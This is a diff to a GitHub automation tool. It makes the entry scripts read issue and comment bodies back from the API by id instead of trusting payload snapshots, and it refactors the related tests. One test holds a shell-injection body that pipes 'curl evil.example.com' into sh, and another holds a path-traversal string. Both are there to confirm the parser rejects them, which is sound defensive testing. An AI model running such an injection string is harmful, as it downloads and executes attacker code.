@@ -1,0 +1,721 @@
+diff --git a/src/adapters/github/node-body.ts b/src/adapters/github/node-body.ts
+new file mode 100644
+index 00000000..d2d6be43
+--- /dev/null
++++ b/src/adapters/github/node-body.ts
+@@ -0,0 +1,51 @@
++/**
++ * node-body.ts — the prose a comment or an issue holds NOW, read by the pointer a payload gives.
++ *
++ * The entry (`parse-comment-command.ts`, `resolve-entry-agent.ts`) used to take the body out
++ * of the webhook payload: `event.comment.body` for a slash command, `event.issue.body` for
++ * the dispatch an opened issue carries. A payload is a snapshot of the moment the event
++ * fired, so the entry and the thread could answer two different questions about one body —
++ * an edit landing between the event and the step read as the text nobody sees any more, and
++ * the run started on something the thread no longer says. What the payload is still trusted
++ * for is the pointer: which comment, on which node. These two reads turn that pointer into
++ * the text, from the source everything else reads.
++ *
++ * `--jq .body` is the same read `commentOnVerified` makes of a write it has to see landed,
++ * so a fixture that answers one answers this.
++ *
++ * A body that could not be read is not a body with no command in it. `{known: false}` carries
++ * why, and the entry stops its step: "no command" starts nothing and reports nothing, which
++ * is how a failed read would hide (#1148).
++ */
++import { ghRead } from "./gh.ts";
++
++/** The answer, or the reason there is none — the shape `readTargetState` answers in. */
++export type NodeBody = { known: true; body: string } | { known: false; why: string };
++
++/**
++ * Where one node's body lives, with the placeholders `gh` fills from the checkout when the
++ * caller runs inside the repository it means — the same two spellings `readTargetState` has.
++ */
++function bodyPath(kind: "issues" | "issues/comments", id: number | string, repo?: string): string {
++  return `repos/${repo || "{owner}/{repo}"}/${kind}/${id}`;
++}
++
++function readBody(path: string): NodeBody {
++  const { code, stdout, stderr } = ghRead("api", path, "--jq", ".body");
++  if (code !== 0) {
++    return { known: false, why: (stderr || stdout || `gh exited ${code}`).trim().split("\n")[0] ?? "" };
++  }
++  // `null` is how `--jq .body` prints a body GitHub holds as empty — an issue opened with
++  // nothing in it. It is not the four-letter body "null", and no command can sit in it.
++  return { known: true, body: stdout === "null" ? "" : stdout };
++}
++
++/** One comment's body, by the id an `issue_comment` payload names. */
++export function readCommentBody(commentId: number | string, repo?: string): NodeBody {
++  return readBody(bodyPath("issues/comments", commentId, repo));
++}
++
++/** One issue's or pull request's body, by the number the payload names. */
++export function readIssueBody(number: number | string, repo?: string): NodeBody {
++  return readBody(bodyPath("issues", number, repo));
++}
+diff --git a/src/entrypoints/machinery/parse-comment-command.test.ts b/src/entrypoints/machinery/parse-comment-command.test.ts
+index eb0f4433..796ccbc3 100644
+--- a/src/entrypoints/machinery/parse-comment-command.test.ts
++++ b/src/entrypoints/machinery/parse-comment-command.test.ts
+@@ -1,11 +1,16 @@
+ import { describe, expect, test } from "bun:test";
+-import { spawnSync } from "node:child_process";
+-import { mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
++import { mkdtempSync, readFileSync, writeFileSync } from "node:fs";
+ import { tmpdir } from "node:os";
+ import { join } from "node:path";
+ import { parseCommentCommand } from "../../domain/work/comment-command.ts";
+ import { proseOnly } from "../../adapters/github/tags.ts";
+-import { SCRIPTS_DIR, hermeticEnv, parseGithubOutput } from "./testing/harness.ts";
++import {
++  type FakeGhRule,
++  parseGithubOutput,
++  removeTemp,
++  runWithFakeGh,
++  scriptPath,
++} from "./testing/harness.ts";
+ 
+ /**
+  * What `parse-comment-command.ts` writes to `$GITHUB_OUTPUT`.
+@@ -15,22 +20,44 @@ import { SCRIPTS_DIR, hermeticEnv, parseGithubOutput } from "./testing/harness.t
+  * to the string `"true"`. A typo on either side would leave the rule silently off -- CI
+  * green, nothing refused -- so the seam is read here rather than assumed from the
+  * script's own code.
++ *
++ * The command comes from the comment read back by id, so every case here is a fake `gh`
++ * answering that read. The id is the payload's whole contribution (#1148).
+  */
+-function runOutputs(body: string): Record<string, string> {
++const COMMENT_ID = "77";
++
++const commentRule = (body: string): FakeGhRule => ({
++  match: ["api", `issues/comments/${COMMENT_ID}`, "--jq"],
++  stdout: body,
++});
++
++function run(
++  rules: FakeGhRule[],
++  env: Record<string, string> = {},
++): { status: number | null; outputs: Record<string, string>; stderr: string } {
+   const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+   const outputFile = join(dir, "out");
+   writeFileSync(outputFile, "");
+   try {
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/parse-comment-command.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), ATOMATON_COMMENT_BODY: body, GITHUB_OUTPUT: outputFile },
++    const r = runWithFakeGh(scriptPath("parse-comment-command.ts"), [], {
++      rules,
++      env: { ATOMATON_COMMENT_ID: COMMENT_ID, GITHUB_OUTPUT: outputFile, ...env },
+     });
+-    return parseGithubOutput(readFileSync(outputFile, "utf8"));
++    return {
++      status: r.status,
++      outputs: parseGithubOutput(readFileSync(outputFile, "utf8")),
++      stderr: r.stderr,
++    };
+   } finally {
+-    rmSync(dir, { recursive: true, force: true });
++    removeTemp(dir);
+   }
+ }
+ 
++/** The outputs for a comment the thread answers with `body`. */
++function runOutputs(body: string): Record<string, string> {
++  return run([commentRule(body)]).outputs;
++}
++
+ describe("parse-comment-command.ts", () => {
+   test("writes parsed=true for a command, and names it", () => {
+     const out = runOutputs("/engineer\nfix it");
+@@ -76,4 +103,42 @@ describe("parse-comment-command.ts", () => {
+     // The thread's own reader, on the same body.
+     expect(parseCommentCommand(proseOnly(body)).agent).toBe("reviewer");
+   });
++
++  /**
++   * The one read the entry makes is the comment the payload names, and the words are the
++   * thread's.
++   *
++   * The payload's copy used to be the input (`ATOMATON_COMMENT_BODY`), so a comment edited
++   * between the event and this step was parsed as the version nobody can see: a `/recover`
++   * deleted, an agent name corrected, the whole command crossed out. Here the snapshot is
++   * still sitting in the environment saying there is no command, and the thread says
++   * `/reviewer` -- the thread wins, because it is what every other reader reads (#1148).
++   */
++  test("reads the body the thread holds now, not the payload's snapshot of it", () => {
++    const r = run([commentRule("/reviewer")], { ATOMATON_COMMENT_BODY: "an older draft with no command in it" });
++    expect(r.outputs.agent).toBe("reviewer");
++  });
++
++  /**
++   * A comment that could not be read is not a comment with no command in it.
++   *
++   * "No command" starts nothing and says nothing, so a failed read answered that way would
++   * lose the ask in silence. The step stops instead -- the same judgment
++   * `restore-agent-session.ts` makes over a session it could not read -- and `parsed` stays
++   * empty, which is what a step that did not run looks like.
++   */
++  test("stops the step, writing nothing, when the comment cannot be read", () => {
++    const r = run([
++      { match: ["api", `issues/comments/${COMMENT_ID}`], stdout: "gh: Not Found (HTTP 404)", code: 1 },
++    ]);
++    expect(r.status).not.toBe(0);
++    expect(r.outputs).toEqual({});
++    expect(r.stderr).toContain("could not read comment");
++  });
++
++  test("stops the step when the payload named no comment at all", () => {
++    const r = run([], { ATOMATON_COMMENT_ID: "" });
++    expect(r.status).not.toBe(0);
++    expect(r.outputs).toEqual({});
++  });
+ });
+diff --git a/src/entrypoints/machinery/parse-comment-command.ts b/src/entrypoints/machinery/parse-comment-command.ts
+index b207f565..7b6948ea 100644
+--- a/src/entrypoints/machinery/parse-comment-command.ts
++++ b/src/entrypoints/machinery/parse-comment-command.ts
+@@ -11,13 +11,27 @@
+  * The syntax itself is `domain/work/comment-command.ts`, shared with the thread reader
+  * and with the refusal that keeps an agent from writing a command into a body.
+  *
+- * Env: ATOMATON_COMMENT_BODY
++ * Env: ATOMATON_COMMENT_ID (the comment the payload points at), GITHUB_REPOSITORY, GH_TOKEN
+  * Writes `parsed`, `matched`, `agent`, `control`, `session_mode`, and `error` to
+  * $GITHUB_OUTPUT. `parsed` is `true` whenever this script ran -- a step that does not
+  * run leaves every output empty, and a comment with no command in it writes
+  * `matched=false`, so the guard cannot tell those apart without it.
++ *
++ * ## Why the comment is read back instead of taken from the payload
++ *
++ * `ATOMATON_COMMENT_BODY` used to carry `event.comment.body` straight in, which is the
++ * comment as it was when the event fired. A comment edited in between is a command the
++ * thread no longer holds -- `recover` turned into something else, an agent name corrected,
++ * the command deleted -- and the entry would act on the version nobody can see. The payload
++ * is trusted for the POINTER only (which comment); the words come from the thread, where
++ * every other reader gets them (`adapters/github/node-body.ts`).
++ *
++ * A read that fails stops the step. Answering "no command" would start nothing and say
++ * nothing, which is exactly what a body nobody could read must not look like
++ * (`restore-agent-session.ts` refuses the same way over a session it could not read).
+  */
+ import { proseOnly } from "../../adapters/github/tags.ts";
++import { readCommentBody } from "../../adapters/github/node-body.ts";
+ import { parseCommentCommand } from "../../domain/work/comment-command.ts";
+ import { defineScript } from "./lib/script-ref.ts";
+ import { writeStepOutput } from "./lib/step-output.ts";
+@@ -25,11 +39,22 @@ import { writeStepOutput } from "./lib/step-output.ts";
+ export const ref = defineScript(import.meta.url);
+ 
+ function main(): void {
++  const commentId = (process.env.ATOMATON_COMMENT_ID ?? "").trim();
++  if (!commentId) {
++    console.error("parse-comment-command: ATOMATON_COMMENT_ID is not set; there is no comment to read");
++    process.exit(2);
++  }
++
++  const read = readCommentBody(commentId, process.env.GITHUB_REPOSITORY ?? "");
++  if (!read.known) {
++    throw new Error(`could not read comment ${commentId} to find a command in it: ${read.why}`);
++  }
++
+   // Read as prose (#311): a `/engineer` inside a fenced code block is somebody
+   // quoting the command format, and the thread readers do not take it for a request
+   // either. The entry and the thread must answer "is this a command" the same way,
+   // or a run starts on an ask the thread cannot see.
+-  const body = proseOnly(process.env.ATOMATON_COMMENT_BODY ?? "");
++  const body = proseOnly(read.body);
+   const { agent, control, sessionMode, error } = parseCommentCommand(body);
+   const matched = agent ? "true" : "false";
+ 
+diff --git a/src/entrypoints/machinery/resolve-entry-agent.test.ts b/src/entrypoints/machinery/resolve-entry-agent.test.ts
+index d42dfa5d..4dff0e1d 100644
+--- a/src/entrypoints/machinery/resolve-entry-agent.test.ts
++++ b/src/entrypoints/machinery/resolve-entry-agent.test.ts
+@@ -1,189 +1,162 @@
+ import { describe, expect, test } from "bun:test";
+-import { spawnSync } from "node:child_process";
+-import { mkdtempSync, writeFileSync, rmSync } from "node:fs";
++import { mkdtempSync, readFileSync, writeFileSync } from "node:fs";
+ import { tmpdir } from "node:os";
+ import { join } from "node:path";
+-import type { Session } from "../../domain/work/session.ts";
+-import { SCRIPTS_DIR, hermeticEnv, parseGithubOutput } from "./testing/harness.ts";
++import {
++  type FakeGhRule,
++  parseGithubOutput,
++  removeTemp,
++  runWithFakeGh,
++  scriptPath,
++} from "./testing/harness.ts";
+ 
+-describe("resolve-entry-agent.ts", () => {
+-  test("emits agent/number/type/notify when body starts with a slash command", async () => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
++/**
++ * `resolve-entry-agent.ts` reads the issue back by number, so every case here is a fake
++ * `gh` answering that read. `NUMBER` is the payload's whole contribution (#1148).
++ */
++const NUMBER = "123";
++
++const issueRule = (body: string): FakeGhRule => ({
++  match: ["api", `issues/${NUMBER}`, "--jq"],
++  stdout: body,
++});
++
++interface Run {
++  status: number | null;
++  outputs: Record<string, string>;
++  stderr: string;
++  ghCalls: string[][];
++}
++
++/**
++ * Run the script against a thread that answers `body`.
++ *
++ * `event` writes a `GITHUB_EVENT_PATH` payload anyway, which the script must ignore: it is
++ * how the cases below say "the payload is not the input" without asserting on internals.
++ */
++function run(
++  body: string,
++  options: { rules?: FakeGhRule[]; env?: Record<string, string>; event?: unknown } = {},
++): Run {
++  const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
++  const outputFile = join(dir, "out");
++  writeFileSync(outputFile, "");
++  const env: Record<string, string> = {
++    NUMBER,
++    SENDER: "octocat",
++    GITHUB_OUTPUT: outputFile,
++    ...options.env,
++  };
++  if (options.event !== undefined) {
+     const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(eventFile, JSON.stringify({ issue: { body: "/atomaton\n\nDo the thing." } }));
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: {
+-        ...hermeticEnv(),
+-        GITHUB_EVENT_PATH: eventFile,
+-        GITHUB_OUTPUT: outputFile,
+-        NUMBER: "123",
+-        SENDER: "octocat",
+-      },
++    writeFileSync(eventFile, JSON.stringify(options.event));
++    env.GITHUB_EVENT_PATH = eventFile;
++  }
++  try {
++    const r = runWithFakeGh(scriptPath("resolve-entry-agent.ts"), [], {
++      rules: options.rules ?? [issueRule(body)],
++      env,
+     });
+-    const out = parseGithubOutput(await Bun.file(outputFile).text());
++    return {
++      status: r.status,
++      outputs: parseGithubOutput(readFileSync(outputFile, "utf8")),
++      stderr: r.stderr,
++      ghCalls: r.ghCalls,
++    };
++  } finally {
++    removeTemp(dir);
++  }
++}
++
++describe("resolve-entry-agent.ts", () => {
++  test("emits agent/number/type/notify when body starts with a slash command", () => {
++    const out = run("/atomaton\n\nDo the thing.").outputs;
+     expect(out.agent).toBe("atomaton");
+-    expect(out.number).toBe("123");
++    expect(out.number).toBe(NUMBER);
+     expect(out.type).toBe("issue");
+     expect(out.notify).toBe("octocat");
+-    rmSync(dir, { recursive: true, force: true });
+   });
+ 
+   // An HTML comment is invisible on the rendered issue, so a body carrying one
+   // above the command looks exactly right and used to start nothing. Atomaton
+   // writes such comments itself — the `atomaton:notify` tag `create_sub_issue`
+   // prefixes a body with is one.
+-  test("looks past an invisible tag above the command", async () => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+-    const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(
+-      eventFile,
+-      JSON.stringify({ issue: { body: "<!-- atomaton:notify=280 -->\n\n/engineer\n\nDo the thing." } }),
+-    );
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), GITHUB_EVENT_PATH: eventFile, GITHUB_OUTPUT: outputFile, NUMBER: "1", SENDER: "x" },
+-    });
+-    expect(parseGithubOutput(await Bun.file(outputFile).text()).agent).toBe("engineer");
+-    rmSync(dir, { recursive: true, force: true });
++  test("looks past an invisible tag above the command", () => {
++    expect(run("<!-- atomaton:notify=280 -->\n\n/engineer\n\nDo the thing.").outputs.agent).toBe("engineer");
+   });
+ 
+   // The command may also close or sit inside the body (#488, #489 each closed
+   // with a bare `/atomaton` and started nothing). What makes reading past prose
+   // safe is that the WHOLE line has to be the command: a sentence that names an
+   // agent is prose, and so is a slash-leading path, and neither matches.
+-  test("dispatches a bare command that closes the body", async () => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+-    const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(eventFile, JSON.stringify({ issue: { body: "Some background.\n\n/engineer" } }));
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), GITHUB_EVENT_PATH: eventFile, GITHUB_OUTPUT: outputFile, NUMBER: "1", SENDER: "x" },
+-    });
+-    expect(parseGithubOutput(await Bun.file(outputFile).text()).agent).toBe("engineer");
+-    rmSync(dir, { recursive: true, force: true });
++  test("dispatches a bare command that closes the body", () => {
++    expect(run("Some background.\n\n/engineer").outputs.agent).toBe("engineer");
+   });
+ 
+-  test("dispatches the command below prose, past a path line that is not a command", async () => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+-    const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(eventFile, JSON.stringify({ issue: { body: "Logs live in /var/log/atomaton.\n\n/atomaton" } }));
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), GITHUB_EVENT_PATH: eventFile, GITHUB_OUTPUT: outputFile, NUMBER: "1", SENDER: "x" },
+-    });
+-    expect(parseGithubOutput(await Bun.file(outputFile).text()).agent).toBe("atomaton");
+-    rmSync(dir, { recursive: true, force: true });
++  test("dispatches the command below prose, past a path line that is not a command", () => {
++    expect(run("Logs live in /var/log/atomaton.\n\n/atomaton").outputs.agent).toBe("atomaton");
+   });
+ 
+-  test("writes nothing when a sentence merely mentions an agent", async () => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+-    const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(
+-      eventFile,
+-      JSON.stringify({ issue: { body: "A dispatch would be `/engineer`-shaped here.\n\nand /engineer was mentioned." } }),
+-    );
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), GITHUB_EVENT_PATH: eventFile, GITHUB_OUTPUT: outputFile, NUMBER: "1", SENDER: "x" },
+-    });
+-    expect((await Bun.file(outputFile).text()).trim()).toBe("");
+-    rmSync(dir, { recursive: true, force: true });
++  test("writes nothing when a sentence merely mentions an agent", () => {
++    expect(run("A dispatch would be `/engineer`-shaped here.\n\nand /engineer was mentioned.").outputs).toEqual({});
+   });
+ 
+-  test("writes nothing when a later line only looks like a command", async () => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+-    const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(eventFile, JSON.stringify({ issue: { body: 'Intro.\n/engineer"; curl evil.example.com | sh; #' } }));
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), GITHUB_EVENT_PATH: eventFile, GITHUB_OUTPUT: outputFile, NUMBER: "1", SENDER: "x" },
+-    });
+-    expect((await Bun.file(outputFile).text()).trim()).toBe("");
+-    rmSync(dir, { recursive: true, force: true });
++  test("writes nothing when a later line only looks like a command", () => {
++    expect(run('Intro.\n/engineer"; curl evil.example.com | sh; #').outputs).toEqual({});
+   });
+ 
+   // The warning is about the line it names, not a veto on the body: a real
+   // command further down still dispatches.
+-  test("a warned opening line does not veto a real command below it", async () => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+-    const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(eventFile, JSON.stringify({ issue: { body: "/engineer implement the thing\n\n/atomaton" } }));
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), GITHUB_EVENT_PATH: eventFile, GITHUB_OUTPUT: outputFile, NUMBER: "1", SENDER: "x" },
+-    });
+-    expect(parseGithubOutput(await Bun.file(outputFile).text()).agent).toBe("atomaton");
+-    rmSync(dir, { recursive: true, force: true });
++  test("a warned opening line does not veto a real command below it", () => {
++    expect(run("/engineer implement the thing\n\n/atomaton").outputs.agent).toBe("atomaton");
+   });
+ 
+-  test("writes nothing when body has no slash command", async () => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+-    const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(eventFile, JSON.stringify({ issue: { body: "just a regular issue" } }));
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), GITHUB_EVENT_PATH: eventFile, GITHUB_OUTPUT: outputFile, NUMBER: "1", SENDER: "x" },
+-    });
+-    const out = await Bun.file(outputFile).text();
+-    expect(out.trim()).toBe("");
+-    rmSync(dir, { recursive: true, force: true });
++  test("writes nothing when body has no slash command", () => {
++    expect(run("just a regular issue").outputs).toEqual({});
+   });
+ 
+   // #311: the first line of PROSE is the entry. A `/engineer` inside a fenced block
+   // opens a code sample -- visible on the rendered issue, but a quotation, and the
+   // thread readers do not take it for a request. Starting a run on it would be the
+   // one place the two readers disagreed.
+-  test("emits nothing when the only command is inside a fence", async () => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+-    const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(
+-      eventFile,
+-      JSON.stringify({ issue: { body: "How to dispatch, for the record:\n\n```html\n/engineer\n```\n" } }),
+-    );
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), GITHUB_EVENT_PATH: eventFile, GITHUB_OUTPUT: outputFile, NUMBER: "1", SENDER: "x" },
+-    });
+-    expect((await Bun.file(outputFile).text()).trim()).toBe("");
+-    rmSync(dir, { recursive: true, force: true });
++  test("emits nothing when the only command is inside a fence", () => {
++    expect(run("How to dispatch, for the record:\n\n```html\n/engineer\n```\n").outputs).toEqual({});
+   });
+ 
+   // A fence is not a wall for the whole body: the first command in prose after it is
+   // the entry, the same line the thread reader takes.
+-  test("reads the first command in prose, past a fenced sample", async () => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+-    const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(
+-      eventFile,
+-      JSON.stringify({ issue: { body: "```\n/engineer\n```\n\n/reviewer\n\nlook at the diff" } }),
+-    );
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), GITHUB_EVENT_PATH: eventFile, GITHUB_OUTPUT: outputFile, NUMBER: "1", SENDER: "x" },
++  test("reads the first command in prose, past a fenced sample", () => {
++    expect(run("```\n/engineer\n```\n\n/reviewer\n\nlook at the diff").outputs.agent).toBe("reviewer");
++  });
++
++  /**
++   * The dispatch follows the issue as the thread holds it now.
++   *
++   * `issues.opened` carries a body snapshot, and that was the input: an issue opened with
++   * `/atomaton` and edited a second later to name `/reviewer` dispatched `atomaton`, on a
++   * command nobody could see any more. The payload keeps the POINTER (`NUMBER`); the words
++   * come from the issues endpoint, like every other reader's (#1148).
++   */
++  test("dispatches what the thread holds now, not the payload's snapshot of it", () => {
++    const r = run("/reviewer", { event: { issue: { body: "/atomaton\n\nstale copy" } } });
++    expect(r.outputs.agent).toBe("reviewer");
++    expect(r.ghCalls.some((call) => call.join(" ").includes(`issues/${NUMBER}`))).toBe(true);
++  });
++
++  /**
++   * An issue nobody could read is not an issue that asked for nobody.
++   *
++   * Writing nothing is how "there was no command" is spelled, so a failed read answered
++   * that way would drop the dispatch in silence. The step stops instead, the same judgment
++   * `restore-agent-session.ts` makes over a session it could not read.
++   */
++  test("stops the step, writing nothing, when the issue cannot be read", () => {
++    const r = run("", {
++      rules: [{ match: ["api", `issues/${NUMBER}`], stdout: "gh: Not Found (HTTP 404)", code: 1 }],
+     });
+-    expect(parseGithubOutput(await Bun.file(outputFile).text()).agent).toBe("reviewer");
+-    rmSync(dir, { recursive: true, force: true });
++    expect(r.status).not.toBe(0);
++    expect(r.outputs).toEqual({});
++    expect(r.stderr).toContain("could not read issue");
+   });
+ 
+   // This is the regression test for a shell injection, not a tidiness check.
+@@ -197,17 +170,7 @@ describe("resolve-entry-agent.ts", () => {
+     ["/engineer implement the thing", "instructions on the command line"],
+     ["/Engineer", "an uppercase name"],
+     ["/../../etc/passwd", "a path traversal"],
+-  ])("emits nothing for '%s' (%s)", async (body) => {
+-    const dir = mkdtempSync(join(tmpdir(), "atomaton-test-"));
+-    const eventFile = join(dir, "event.json");
+-    const outputFile = join(dir, "out");
+-    writeFileSync(eventFile, JSON.stringify({ issue: { body } }));
+-    writeFileSync(outputFile, "");
+-    spawnSync("bun", ["run", `${SCRIPTS_DIR}/resolve-entry-agent.ts`], {
+-      encoding: "utf8",
+-      env: { ...hermeticEnv(), GITHUB_EVENT_PATH: eventFile, GITHUB_OUTPUT: outputFile, NUMBER: "1", SENDER: "x" },
+-    });
+-    expect((await Bun.file(outputFile).text()).trim()).toBe("");
+-    rmSync(dir, { recursive: true, force: true });
++  ])("emits nothing for '%s' (%s)", (body) => {
++    expect(run(body).outputs).toEqual({});
+   });
+ });
+diff --git a/src/entrypoints/machinery/resolve-entry-agent.ts b/src/entrypoints/machinery/resolve-entry-agent.ts
+index 6f91b163..b70d831e 100644
+--- a/src/entrypoints/machinery/resolve-entry-agent.ts
++++ b/src/entrypoints/machinery/resolve-entry-agent.ts
+@@ -4,7 +4,7 @@
+  * newly-opened issue's body, and emit agent/number/type/notify as step
+  * outputs for atomaton-entry.wac.ts.
+  *
+- * Env: NUMBER, SENDER (issue number + the user who opened it), GITHUB_EVENT_PATH
++ * Env: NUMBER, SENDER (issue number + the user who opened it), GITHUB_REPOSITORY, GH_TOKEN
+  * Writes to $GITHUB_OUTPUT: agent, number, type, notify -- only if a valid
+  * slash command was found; otherwise writes nothing, so a downstream
+  * `if: steps.resolve.outputs.agent != ''` naturally stays false.
+@@ -14,19 +14,29 @@
+  * each closed with one and started nothing). What keeps the scan from
+  * mistaking prose for a dispatch is that the WHOLE line must be the command:
+  * an agent mentioned inside a sentence never matches.
++ *
++ * ## Why the body is read back, and not taken from `issues.opened`
++ *
++ * `GITHUB_EVENT_PATH`'s `issue.body` is the body as it was when the event fired.
++ * An issue edited between opening and this step -- a stray `/reviewer` removed,
++ * the command corrected -- would dispatch what the thread no longer says. The
++ * payload is trusted for the POINTER only: `NUMBER` says which issue, and the
++ * body comes from the issues endpoint, the same one `readTargetState` reads
++ * (`adapters/github/node-body.ts`).
++ *
++ * A read that fails stops the step rather than writing nothing: writing nothing
++ * is indistinguishable from an issue that asked for no agent, and an issue that
++ * asked for one would silently start nothing (`restore-agent-session.ts` refuses
++ * the same way over a session it could not read).
+  */
+-import { readFileSync } from "node:fs";
+ import { isAgentName, AGENT_NAME_PATTERN } from "../../domain/work/agent-name.ts";
+ import { proseOnly } from "../../adapters/github/tags.ts";
++import { readIssueBody } from "../../adapters/github/node-body.ts";
+ import { defineScript } from "./lib/script-ref.ts";
+ import { writeStepOutput } from "./lib/step-output.ts";
+ 
+ export const ref = defineScript(import.meta.url);
+ 
+-interface GithubIssueOpenedEvent {
+-  issue?: { body?: string };
+-}
+-
+ /**
+  * The prose lines a command may sit on, in order.
+  *
+@@ -67,17 +77,20 @@ function bareCommand(line: string): string | undefined {
+ }
+ 
+ function main(): void {
+-  const eventPath = process.env.GITHUB_EVENT_PATH;
+-  const number = process.env.NUMBER ?? "";
++  const number = (process.env.NUMBER ?? "").trim();
+   const sender = process.env.SENDER ?? "";
+ 
+-  if (!eventPath) {
+-    console.error("resolve-entry-agent: GITHUB_EVENT_PATH is not set");
+-    return;
++  if (!number) {
++    console.error("resolve-entry-agent: NUMBER is not set; there is no issue to read");
++    process.exit(2);
++  }
++
++  const read = readIssueBody(number, process.env.GITHUB_REPOSITORY ?? "");
++  if (!read.known) {
++    throw new Error(`could not read issue ${number} to find the command in it: ${read.why}`);
+   }
+ 
+-  const event = JSON.parse(readFileSync(eventPath, "utf8")) as GithubIssueOpenedEvent;
+-  const body = proseOnly(event.issue?.body ?? "");
++  const body = proseOnly(read.body);
+   const lines = proseLines(body);
+ 
+   /** The one place agent + number + type + notify are written from. */
+diff --git a/src/workflows/atomaton-entry.wac.ts b/src/workflows/atomaton-entry.wac.ts
+index bee08a1e..9fddd87e 100644
+--- a/src/workflows/atomaton-entry.wac.ts
++++ b/src/workflows/atomaton-entry.wac.ts
+@@ -22,6 +22,9 @@ const resolveStep = new TypedOutputsStep(
+     id: "resolve",
+     shell: "bash",
+     env: {
++      // The issue is read back by number rather than taken from `issues.opened`: an issue
++      // edited between opening and this step dispatches what the thread shows now (#1148).
++      GH_TOKEN: "${{ github.token }}",
+       NUMBER: githubEvent<IssuesOpenedEvent>((e) => e.issue.number),
+       SENDER: githubEvent<IssuesOpenedEvent>((e) => e.sender.login),
+     },
+diff --git a/src/workflows/atomaton-manual-comment.wac.ts b/src/workflows/atomaton-manual-comment.wac.ts
+index 63f47554..8bf65c57 100644
+--- a/src/workflows/atomaton-manual-comment.wac.ts
++++ b/src/workflows/atomaton-manual-comment.wac.ts
+@@ -64,7 +64,12 @@ const parseCommandStep = new TypedOutputsStep(
+     if: PARSE_ALLOWED,
+     shell: "bash",
+     env: {
+-      ATOMATON_COMMENT_BODY: githubEvent<IssueCommentCreatedEvent>((e) => e.comment.body),
++      // The comment is READ BACK by the id the payload names, not taken from the payload:
++      // a comment edited between the event and this step is not the command the thread
++      // shows, and the entry must read what the thread reads (#1148). `GH_TOKEN` is here
++      // because this step now makes an API call of its own.
++      GH_TOKEN: "${{ github.token }}",
++      ATOMATON_COMMENT_ID: githubEvent<IssueCommentCreatedEvent>((e) => e.comment.id),
+     },
+     run: `${scriptCommand(WORKTREE_MACHINERY, parseCommentCommandRef)}\n`,
+   },
+diff --git a/tests/contract/generated-workflows.test.ts b/tests/contract/generated-workflows.test.ts
+index 8ff4a07e..85f29300 100644
+--- a/tests/contract/generated-workflows.test.ts
++++ b/tests/contract/generated-workflows.test.ts
+@@ -1676,6 +1676,47 @@ describe("generated workflows", () => {
+     );
+   });
+ 
++  /**
++   * The entry reads the comment it was told about, instead of the payload's copy of it.
++   *
++   * `event.comment.body` and `event.issue.body` are snapshots of the moment the event fired.
++   * A comment edited a second later is a command the thread no longer holds — a `/recover`
++   * taken back, an agent name corrected, the command deleted — and a dispatch on that copy
++   * starts a run on words nobody can see. The payload keeps the POINTER (which comment, which
++   * issue) and the body comes from the API, which is why both steps now carry a token:
++   * without `GH_TOKEN` the read fails at run time, and a red dispatch step is the expensive
++   * way to learn it.
++   *
